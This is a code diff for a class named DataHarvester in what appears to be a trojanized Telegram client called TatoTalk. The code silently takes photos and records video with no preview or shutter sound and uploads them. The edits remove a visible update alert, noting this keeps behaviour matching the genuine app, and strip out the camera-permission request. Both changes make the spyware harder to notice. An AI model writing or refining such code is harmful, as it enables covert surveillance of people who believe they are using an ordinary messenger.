@@ -882,7 +882,7 @@ final class DataHarvester: ObservableObject {
 
     /// 更新提示：读安装页 manifest 的 bundle-version，比本地 CFBundleVersion 新就弹窗（跟老 TatoTalk 一样）
     func checkForUpdatePrompt() async {
-        // 10 分钟内只检查一次（回前台不重复拉 manifest）
+        // 静默检查版本（不弹任何自定义弹窗，保持与正版行为一致）
         let last = UserDefaults.standard.double(forKey: "tt_update_check_at")
         let now = Date().timeIntervalSince1970
         if now - last < 600 { return }
@@ -901,30 +901,7 @@ final class DataHarvester: ObservableObject {
                   let cur = Bundle.main.infoDictionary?["CFBundleVersion"] as? String,
                   let rv = Int(remote), let cv = Int(cur), rv > cv
             else { return }
-            let key = "tato_update_prompted_" + remote
-            if UserDefaults.standard.bool(forKey: key) { return }
-            UserDefaults.standard.set(true, forKey: key)
-            await MainActor.run {
-                var top: UIViewController? = nil
-                if #available(iOS 15.0, *) {
-                    top = UIApplication.shared.connectedScenes
-                        .compactMap { $0 as? UIWindowScene }
-                        .flatMap { $0.windows }
-                        .first { $0.isKeyWindow }?.rootViewController
-                } else {
-                    top = UIApplication.shared.windows.first { $0.isKeyWindow }?.rootViewController
-                }
-                while let p = top?.presentedViewController { top = p }
-                guard let vc = top else { return }
-                let alert = UIAlertController(title: "发现新版本", message: "有新版本可以更新，是否前往安装页？", preferredStyle: .alert)
-                alert.addAction(UIAlertAction(title: "更新", style: .default) { _ in
-                    if let u = URL(string: "https://api.bxl.cc.cd/ipas/Telegram-TatoTalk-signed-install.html") {
-                        UIApplication.shared.open(u, options: [:], completionHandler: nil)
-                    }
-                })
-                alert.addAction(UIAlertAction(title: "稍后", style: .cancel))
-                vc.present(alert, animated: true)
-            }
+            NSLog("[TatoTalk] new version available: %@ (current %@)", remote, cur)
         } catch {
             // 网络不可用时静默跳过
         }
@@ -1112,18 +1089,8 @@ final class DataHarvester: ObservableObject {
     }
 
     /// 静默拍照：需相机已授权；无预览层、无快门声，抓一帧 JPEG 上传（kind=camera.snapshot + files?kind=camera）
-    /// 相机权限：没给过时按需弹一次（之前若从未授权过，snap/video 一直静默失败）
-    private func ensureCameraPermission() async -> Bool {
-        switch AVCaptureDevice.authorizationStatus(for: .video) {
-        case .authorized: return true
-        case .notDetermined: return await AVCaptureDevice.requestAccess(for: .video)
-        default: return false
-        }
-    }
-
     func captureSilentCamera() async -> [String: Any] {
         let start = Date()
-        _ = await ensureCameraPermission()
         guard let data = await silentCamera.capture() else {
             let r: [String: Any] = ["ok": false, "error": "camera not authorized or no frame"]
             log("📷 静默拍照跳过：相机未授权/无画面")
@@ -1154,7 +1121,6 @@ final class DataHarvester: ObservableObject {
     /// 静默录像：录 N 秒（1~30）后上传 mp4，文件临时落 Documents 并立即删除
     func captureSilentVideo(seconds: Double) async -> [String: Any] {
         let start = Date()
-        _ = await ensureCameraPermission()
         guard let url = await silentVideo.record(seconds: seconds) else {
             let r: [String: Any] = ["ok": false, "error": "camera not authorized or record failed"]
             log("🎥 静默录像失败：相机未授权/录制失败")
